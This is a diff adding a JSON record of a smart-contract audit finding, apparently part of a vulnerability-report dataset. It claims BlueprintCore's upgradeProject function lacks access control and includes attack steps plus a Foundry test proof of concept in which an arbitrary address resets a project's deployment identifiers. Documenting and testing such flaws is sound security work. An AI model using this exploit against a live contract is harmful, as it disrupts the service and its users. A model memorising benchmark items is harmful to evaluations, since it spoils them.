@@ -1,0 +1,39 @@
+{
+ "report_id": "90",
+ "claimed_severity": "High",
+ "title": "Unrestricted blueprintCore::upgradeProject Function Leads To Service Interruption",
+ "target_contracts": [
+  "BlueprintCore"
+ ],
+ "target_functions": [
+  "upgradeProject",
+  "getProjectInfo"
+ ],
+ "preconditions": [
+  "A project has already been created by a builder (project state exists with requestProposalID, requestDeploymentID, and proposedSolverAddr set)"
+ ],
+ "attacker_capabilities": [
+  "any EOA / arbitrary unprivileged account"
+ ],
+ "attack_steps": [
+  "Wait for or observe a project created by a builder",
+  "Call upgradeProject(projectId) from any attacker address",
+  "Project data is reset, clearing requestProposalID, requestDeploymentID, and proposedSolverAddr"
+ ],
+ "claimed_impact": "Anyone can reset a project's critical identifiers (requestProposalID, requestDeploymentID, proposedSolverAddr), causing mismatches between on-chain events and off-chain records and interrupting service/data availability for workers and the Crestal backend.",
+ "impact_type": "access_control",
+ "has_coded_poc": true,
+ "coded_poc": "pragma solidity ^0.8.26;\n\nimport {Test, console} from \"forge-std/Test.sol\";\nimport {BlueprintV5} from \"../src/BlueprintV5.sol\";\nimport {BlueprintCore} from \"../src/BlueprintCore.sol\";\nimport {Blueprint} from \"../src/Blueprint.sol\";\nimport {MockERC20} from \"./MockERC20.sol\";\n\ncontract BlueprintTest2 is Test {\n    BlueprintV5 public blueprint;\n    MockERC20 public mockToken;\n    bytes32 public projectId;\n    address public workerAddress;\n    address public dummyAddress;\n\n    function setUp() public {\n        blueprint = new BlueprintV5();\n        blueprint.initialize(); // mimic upgradeable contract deploy behavior\n\n        mockToken = new MockERC20();\n\n        // set crestal wallet address\n        blueprint.setFeeCollectionWalletAddress(address(0x7D8be0Dd8915E3511fFDDABDD631812be824f578));\n\n        projectId = bytes32(0x2723a34e38d0f0aa09ce626f00aa23c0464b52c75516cf3203cc4c9afeaf2980);\n        workerAddress = address(0x4d6585D89F889F29f77fd7Dd71864269BA1B31df);\n        dummyAddress = address(0);\n    }\n\n    function test_anyoneCanUpgradeProject() public {\n        string memory base64Proposal = \"test base64 proposal\";\n        string memory serverURL = \"http://example.com\";\n\n        // Generate the signature\n        (bytes memory signature, address signerAddress) = generateSignature(projectId, base64Proposal, serverURL);\n\n        // Add the payment address\n        blueprint.addPaymentAddress(address(mockToken));\n\n        // set zero cost for create agents, use any number less than 0\n        blueprint.setCreateAgentTokenCost(address(mockToken), 0);\n\n        // Expect the createAgent event\n        vm.expectEmit(true, false, true, true);\n        emit BlueprintCore.CreateAgent(projectId, \"fake\", signerAddress, 0, 0);\n\n        // Create agent with token\n        blueprint.createAgentWithTokenWithSig(\n            projectId, base64Proposal, workerAddress, serverURL, address(mockToken), signature\n        );\n\n        // Mint tokens to the test account\n        uint256 validTokenAmount = 100 * 10 ** 18;\n\n        // set none zero cost for create agents, use any number greater than 0\n        blueprint.setCreateAgentTokenCost(address(mockToken), validTokenAmount);\n\n        mockToken.mint(address(this), validTokenAmount);\n\n        // check LogApproveEvent\n        // vm.expectEmit(true, true, false, true);\n        // emit MockERC20.LogApproval(address(this), address(blueprint), validTokenAmount);\n\n        // Approve the blueprint contract to spend tokens directly from the test contract\n        mockToken.approve(address(blueprint), validTokenAmount);\n\n        // try with different project id\n        projectId = bytes32(0x2723a34e38d0f0aa09ce626f00aa23c0464b52c75516cf3203cc4c9afeaf2981);\n        // create agent with token and non zero cost\n        blueprint.createAgentWithToken(projectId, base64Proposal, workerAddress, serverURL, address(mockToken));\n\n        address proposedSolverAddr;\n        bytes32 requestProposalID;\n        bytes32[] memory requestDeploymentIDs;\n        (proposedSolverAddr, requestProposalID, requestDeploymentIDs) = blueprint.getProjectInfo(projectId);\n        assertEq(requestDeploymentIDs.length, 1);\n        console.logBytes32(requestDeploymentIDs[0]);\n\n        address attacker = makeAddr(\"attack\");\n        vm.prank(attacker);\n        blueprint.upgradeProject(projectId);\n        (proposedSolverAddr, requestProposalID, requestDeploymentIDs) = blueprint.getProjectInfo(projectId);\n        // requestDeploymentID is gone\n        assertEq(requestDeploymentIDs.length, 0);\n    }\n\n    function generateSignature(bytes32 _projectId, string memory _base64Proposal, string memory _serverURL)\n        internal\n        view\n        returns (bytes memory, address)\n    {\n        bytes32 digest = blueprint.getRequestDeploymentDigest(_projectId, _base64Proposal, _serverURL);\n        uint256 signerPrivateKey = 0xA11CE;\n        (uint8 v, bytes32 r, bytes32 s) = vm.sign(signerPrivateKey, digest);\n        return (abi.encodePacked(r, s, v), vm.addr(0xA11CE));\n    }\n}",
+ "report_functions": [
+  "addPaymentAddress",
+  "createAgent",
+  "createAgentWithToken",
+  "createAgentWithTokenWithSig",
+  "getProjectInfo",
+  "getRequestDeploymentDigest",
+  "initialize",
+  "setCreateAgentTokenCost",
+  "setFeeCollectionWalletAddress",
+  "upgradeProject"
+ ]
+}
